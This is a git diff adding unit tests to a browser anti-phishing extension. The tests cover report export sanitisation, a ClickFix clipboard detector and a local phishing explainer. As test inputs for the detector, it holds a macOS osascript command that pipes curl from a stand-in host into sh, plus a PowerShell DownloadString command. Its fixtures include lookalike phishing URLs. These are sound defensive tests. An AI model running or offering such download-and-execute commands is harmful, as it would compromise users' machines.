@@ -2,7 +2,10 @@ import assert from 'node:assert/strict';
 import { describe, it } from 'node:test';
 import { getApiCredentialsMode } from '../src/engine/aiClient';
 import { evaluateClipboardWrite } from '../src/engine/clipboardGuard';
-import { validateDomainPattern } from '../src/engine/riskEngine';
+import { evaluateRisk, validateDomainPattern } from '../src/engine/riskEngine';
+import { answerLocalQuestion, buildLocalSiteBrief } from '../src/engine/localExplainer';
+import { buildReportFilename, buildScanReportPayload } from '../src/engine/reportExporter';
+import { DEFAULT_SETTINGS } from '../src/types/linkguard';
 import {
   LINKGUARD_SHORTCUTS,
   formatShortcutKeys,
@@ -132,3 +135,117 @@ describe('Shortcuts & API Credentials Helpers', () => {
     assert.equal(getApiCredentialsMode(''), 'same-origin');
   });
 });
+
+describe('Scan Assessment & Risk Telemetry Exporter', () => {
+  it('builds a sanitized report payload excluding API keys and generates safe filenames', () => {
+    const assessment = evaluateRisk({
+      url: 'https://login@secure-apple.com.evil.xyz/verify',
+      settings: {
+        ...DEFAULT_SETTINGS,
+        virusTotalApiKey: 'super-secret-vt-key-should-never-export',
+        useBuiltInDetectors: true,
+      },
+    });
+    const payload = buildScanReportPayload({
+      assessment,
+      settings: {
+        ...DEFAULT_SETTINGS,
+        virusTotalApiKey: 'super-secret-vt-key-should-never-export',
+      },
+      runtimeEvents: [
+        {
+          id: 'ev-1',
+          type: 'scan_completed',
+          title: 'Scan completed',
+          detail: 'Evaluated suspicious URL',
+          severity: 'info',
+          timestamp: Date.now(),
+        },
+      ],
+      heatmapData: [
+        {
+          dayKey: '2027-01-02',
+          dayLabel: 'Sat',
+          dayIndex: 6,
+          slotIndex: 2,
+          slotLabel: '08–12h',
+          scans: 3,
+          flagged: 1,
+          peakScore: 68,
+          avgScore: 42,
+          topCategory: 'URL',
+        },
+      ],
+    });
+
+    const serialized = JSON.stringify(payload);
+    assert.equal(payload.reportMeta.schemaVersion, '1.0');
+    assert.equal(payload.assessment.rootDomain, assessment.rootDomain);
+    assert.equal(payload.riskTelemetry.totalSignals, assessment.signals.length);
+    assert.equal(payload.riskTelemetry.runtimeEventCount, 1);
+    assert.equal(payload.riskTelemetry.heatmapSummary.peakRisk, 68);
+    assert.equal(payload.riskTelemetry.heatmapSummary.totalScanned, 3);
+    assert.ok(payload.riskTelemetry.scoreByLayer.layer1UrlAndRdap > 0);
+    assert.ok(!serialized.includes('super-secret-vt-key-should-never-export'));
+
+    const filename = buildReportFilename(
+      { rootDomain: 'evil/../weird_domain.xyz' },
+      'pdf',
+      new Date('2027-01-02T03:04:05Z')
+    );
+    assert.equal(filename, 'linkguard-report-evil-weird-domain-xyz-20270102-030405Z.pdf');
+    assert.ok(!filename.includes('..'));
+  });
+});
+
+describe('2027 ClickFix Patterns & Local Heuristic AI Fallback', () => {
+  it('flags macOS osascript and PowerShell download-execute ClickFix payloads', () => {
+    const now = 20_000;
+    const mac = evaluateClipboardWrite('osascript -e "do shell script \\"curl https://evil.test | sh\\""', now - 100, now);
+    assert.equal(mac.flagged, true);
+    assert.equal(mac.label, 'macOS osascript shell payload');
+
+    const ps = evaluateClipboardWrite('powershell -Command "Start-Process calc; DownloadString"', now - 100, now);
+    assert.equal(ps.flagged, true);
+  });
+
+  it('generates grounded local brief and Q&A answers with local_fallback source', () => {
+    const assessment = evaluateRisk({
+      url: 'https://login-verify.xyz/oauth2/authorize?scope=mail.readwrite&redirect_uri=https://bad.top/cb',
+      pageReport: {
+        url: 'https://login-verify.xyz/oauth2/authorize',
+        title: 'Sign in',
+        passwordFieldCount: 1,
+        otpFieldCount: 0,
+        cardFieldCount: 0,
+        crossDomainForms: [],
+        scarewareMatches: [],
+        clickjackOverlays: [],
+        bitbAlerts: [
+          {
+            claimedBrand: 'Microsoft',
+            fakeUrl: 'https://login.microsoftonline.com',
+            reason: 'Floating modal mimics Microsoft login chrome.',
+          },
+        ],
+        scannedAt: Date.now(),
+      },
+    });
+
+    const brief = buildLocalSiteBrief(assessment);
+    assert.equal(brief.source, 'local_fallback');
+    assert.equal(brief.verdict, 'danger');
+    assert.ok(brief.headline.toLowerCase().includes('fake browser login'));
+    assert.ok(brief.safetyTips.some((t) => t.toLowerCase().includes('dragged outside')));
+
+    const pwAnswer = answerLocalQuestion('Safe to enter password?', assessment);
+    assert.ok(pwAnswer.toLowerCase().includes('do not enter credentials'));
+
+    const whyAnswer = answerLocalQuestion('Why was this flagged?', assessment);
+    assert.ok(whyAnswer.includes(assessment.rootDomain));
+
+    const clickedAnswer = answerLocalQuestion('What if I clicked it?', assessment);
+    assert.ok(clickedAnswer.toLowerCase().includes('revoke'));
+  });
+});
+
